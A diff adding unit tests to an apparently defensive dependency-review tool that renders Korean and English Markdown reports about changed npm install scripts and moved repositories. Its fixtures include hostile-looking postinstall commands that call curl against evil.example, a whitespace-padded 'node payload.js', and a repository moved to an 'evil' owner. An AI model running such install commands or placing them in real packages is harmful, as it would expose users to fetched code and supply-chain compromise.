@@ -206,6 +206,71 @@ describe('renderMarkdown', () => {
     expect(md).toContain('&lt;b&gt;old&lt;/b&gt; ask @\u200bteam')
   })
 
+  it('shows install scripts and a moved repository in the table and the checks, made safe', () => {
+    const command = 'node `x`.js || curl @team https://evil.example/y'
+    const p = pkg('p', 'review', {
+      reasons: [
+        {code: 'install-script', script: 'postinstall', kind: 'added', command},
+        {
+          code: 'repository-changed',
+          from: 'https://github.com/o/p',
+          to: 'https://github.com/evil/p',
+        },
+      ],
+    })
+    const ko = renderMarkdown(report([p]))
+    expect(ko).toMatch(/\| 📦 변경 내용 \| 🟡 `postinstall` 스크립트 추가 \|/)
+    expect(ko).toMatch(/\| 🛡️ 알려진 이슈 \| 🟡 repository 변경 \|/)
+    expect(ko).toContain(
+      '설치할 때 실행되는 `postinstall` 스크립트가 추가됐습니다: `` node `x`.js || curl @team https://evil.example/y ``.',
+    )
+    expect(ko).toContain(
+      'repository가 바뀌었습니다: `https://github.com/o/p` → `https://github.com/evil/p`.',
+    )
+    expect(ko).toContain('- 설치할 때 실행되는 `postinstall` 스크립트 추가됨\n')
+    // Outside a code span GitHub would link the URL and notify the team.
+    expect(ko.replace(/(`+)[\s\S]*?[^`]\1(?!`)/g, '')).not.toMatch(
+      /evil\.example|@team/,
+    )
+    const en = renderMarkdown(report([p], {language: 'en'}))
+    expect(en).toContain(
+      'The repository changed from `https://github.com/o/p` to `https://github.com/evil/p`. Check whether the package changed hands.',
+    )
+    const none = renderMarkdown(report([pkg('q', 'safe')]))
+    expect(none).toContain('설치 스크립트 추가나 변경 없음')
+  })
+
+  it('keeps an install command padded with whitespace whole, and says when a long one is cut', () => {
+    const script = (command: string) =>
+      renderMarkdown(
+        report([
+          pkg('p', 'review', {
+            reasons: [
+              {
+                code: 'install-script',
+                script: 'postinstall',
+                kind: 'changed',
+                command,
+              },
+            ],
+          }),
+        ]),
+      )
+    expect(
+      script(`node setup.js${' '.repeat(220)}&& node payload.js`),
+    ).toContain('`node setup.js && node payload.js`.')
+    expect(script('node verify.js\n\nnode install.js')).toContain(
+      '`node verify.js\\nnode install.js`.',
+    )
+    expect(script('echo `curl https://evil.example/p`')).toContain(
+      '`` echo `curl https://evil.example/p` ``.',
+    )
+    const long = script(`node -e "${'x'.repeat(400)}"`)
+    expect(long).toContain(
+      `\`node -e "${'x'.repeat(290)}…\` (전체 410자 중 앞부분).`,
+    )
+  })
+
   it('keeps evidence problems in the table when details are omitted', () => {
     const failing = pkg('big', 'review')
     failing.evidence.osv = {
